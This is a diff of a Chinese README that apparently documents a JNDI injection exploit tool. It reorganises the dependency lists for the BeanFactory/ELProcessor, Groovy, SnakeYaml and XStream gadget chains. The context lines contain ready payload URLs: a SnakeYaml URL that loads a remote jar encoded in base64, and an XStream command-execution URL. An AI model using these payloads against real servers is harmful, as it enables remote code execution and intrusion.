@@ -15,10 +15,11 @@ com.sun.jndi.ldap.object.trustURLCodebase 的默认值设置为 false ，即默�
 
 # 本地工厂类加载
 
+org.apache.naming.factory.BeanFactory
+
 ## ELProcessor
 
 依赖:
-- org.apache.naming.factory.BeanFactory
 - javax.el.ELProcessor
 
 9.0.63后forceString选项已作为安全强化措施删除。
@@ -31,8 +32,7 @@ tomcat-embed-core || tomcat-catalina <= 9.0.62 （Spring Boot Starter Tomcat <= 
 
 # Groovy
 
-依赖: 
-- org.apache.naming.factory.BeanFactory
+依赖:
 - groovy.lang.GroovyShell
 
 ```
@@ -75,7 +75,8 @@ ldap://127.0.0.1:1389/ldap2rmi/rmi参数
 
 # SnakeYaml
 
-依赖：org.yaml.snakeyaml.Yaml
+依赖：
+- org.yaml.snakeyaml.Yaml
 
 ```
 ldap://127.0.0.1:1389/snakeyaml/url/base64/aHR0cDovLzEyNy4wLjAuMS8xLmphcg==
@@ -83,7 +84,8 @@ ldap://127.0.0.1:1389/snakeyaml/url/base64/aHR0cDovLzEyNy4wLjAuMS8xLmphcg==
 
 # XStream
 
-依赖：com.thoughtworks.xstream.XStream
+依赖：
+- com.thoughtworks.xstream.XStream
 
 ```
 ldap://127.0.0.1:1389/xstream/command/calc
